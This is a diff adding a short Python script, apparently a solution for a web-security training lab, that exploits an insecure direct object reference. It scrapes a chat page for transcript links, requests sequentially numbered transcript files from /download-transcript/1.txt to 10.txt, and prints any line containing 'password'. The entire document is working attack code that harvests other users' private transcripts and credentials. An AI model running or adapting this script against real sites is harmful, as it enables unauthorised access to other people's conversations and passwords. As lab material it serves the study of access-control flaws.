@@ -1,0 +1,18 @@
+import re
+import requests
+
+base_url = input("Enter the lab URL: ").strip().rstrip("/")
+
+
+chat = requests.get(f"{base_url}/chat", timeout=30)
+links = re.findall(r'(/[^"\'\s]*download-transcript/[^"\'\s]*)', chat.text)
+print(f"[*] Transcript links found: {links[:3]}")
+
+
+for n in range(1, 11):
+    r = requests.get(f"{base_url}/download-transcript/{n}.txt", timeout=30)
+    if r.status_code != 200:
+        continue
+    for line in r.text.splitlines():
+        if "password" in line.lower():
+            print(f"[*] Transcript {n}: {line.strip()}")
